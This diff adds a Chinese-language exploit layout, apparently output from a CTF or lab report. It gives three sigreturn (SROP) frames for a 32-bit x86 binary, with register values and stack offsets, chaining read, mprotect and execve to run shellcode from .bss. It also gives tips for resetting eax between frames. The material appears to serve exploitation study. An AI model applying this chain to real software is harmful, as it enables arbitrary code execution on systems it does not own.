@@ -1,0 +1,32 @@
+链：read(0, bss, 0x100) → mprotect(bss, 0x1000, 7) → execve(bss)
+
+===== ① read 第二阶段进 bss（frame 80 字节）
+  eax  = 0x00000003    偏移 0x2c
+  ebx  = 0x00000000    偏移 0x20
+  ecx  = 0x0804ca60    偏移 0x28
+  edx  = 0x00000100    偏移 0x24
+  esp  = 0x0804cb60    偏移 0x1c
+  eip  = 0x0804875f    偏移 0x38
+
+===== ② 把 bss 改成可执行（frame 80 字节）
+  eax  = 0x0000007d    偏移 0x2c
+  ebx  = 0x0804c000    偏移 0x20
+  ecx  = 0x00001000    偏移 0x28
+  edx  = 0x00000007    偏移 0x24
+  esp  = 0x0804cc60    偏移 0x1c
+  eip  = 0x0804875f    偏移 0x38
+
+===== ③ 执行 bss 上的 shellcode（frame 80 字节）
+  eax  = 0x0000000b    偏移 0x2c
+  ebx  = 0x0804ca60    偏移 0x20
+  ecx  = 0x00000000    偏移 0x28
+  edx  = 0x00000000    偏移 0x24
+  esp  = 0x0804cd60    偏移 0x1c
+  eip  = 0x0804875f    偏移 0x38
+
+接续方式：这段 syscall 必须能顺手把 eax 变回 119——
+  ① 用 read 的返回值（读到 119 字节），随后 `int 0x80; ret` 直接再进 sigreturn；
+  ② 或者让 eip 落在 pop eax … int 0x80 这类 gadget 上，由栈上的常量重设 eax=119。
+
+注意：本脚本只做布局计算。要在本机真跑这条链，仍需要能执行 rt_sigreturn 的
+内核；qemu/Rosetta 模拟层下这一步不可靠（见报告 4.9 节的环境说明）。
